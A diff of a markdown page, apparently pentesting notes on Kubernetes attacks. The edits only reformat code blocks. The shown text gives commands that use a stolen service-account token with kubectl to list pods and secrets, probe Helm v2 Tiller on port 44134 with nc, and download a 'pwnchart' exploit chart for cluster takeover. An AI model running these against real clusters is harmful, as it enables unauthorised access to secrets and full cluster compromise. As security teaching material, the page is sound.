@@ -35,7 +35,7 @@ curl -v -H 'Authorization: Bearer <TOKEN>' https://<API_SERVER>/...
 
 If the machine has `kubectl` installed (or you download a [static binary](https://kubernetes.io/docs/tasks/tools/install-kubectl-linux/#install-kubectl-binary-with-curl-on-linux)), it is also possible to simply use it instead of manual `curl` commands. Some similar and useful commands are:
 
-<pre class="language-shell-session"><code class="lang-shell-session"># # List everything
+<pre class="language-shellscript"><code class="lang-shellscript"># # List everything
 <strong>$ kubectl get all --token $TOKEN --server $API_SERVER --insecure-skip-tls-verify
 </strong><strong>$ kubectl get pods     # List pods
 </strong><strong>$ kubectl get secrets  # List secrets
@@ -52,7 +52,7 @@ At the time of writing, [Helm](https://helm.sh/) V3 is the newest version, but m
 
 Taken from [here](https://madhuakula.com/kubernetes-goat/docs/scenarios/scenario-9/helm-v2-tiller-to-pwn-kubernetes-cluster-takeover/welcome), you can test the TCP connection on port `44134` and verify the version:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ nc -v tiller-deploy.kube-system 44134
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ nc -v tiller-deploy.kube-system 44134
 </strong>Connection to tiller-deploy.kube-system 44134 port [tcp/*] succeeded!
 <strong>$ helm version
 </strong>Client: &#x26;version.Version{SemVer:"v2.0.0", GitCommit:"ff52399e51bb880526e9cd0ed8386f6433b74da1", GitTreeState:"clean"}
@@ -64,8 +64,8 @@ To start exploiting this, a ready-to-use template exists that requires some mini
 {% embed url="https://github.com/Ruil1n/helm-tiller-pwn" %}
 
 ```shell-session
-$ curl -o ./pwnchart.tgz https://github.com/Ruil1n/helm-tiller-pwn/raw/main/pwnchart-0.1.0.tgz
-$ tar xvf ./pwnchart.tgz
+curl -o ./pwnchart.tgz https://github.com/Ruil1n/helm-tiller-pwn/raw/main/pwnchart-0.1.0.tgz
+tar xvf ./pwnchart.tgz
 ```
 
 Inside the newly created `./pwnchart` folder there are two files, `clusterrole.yaml` and `clusterrolebiniding.yaml`, in the `templates/` folder that require the following change:
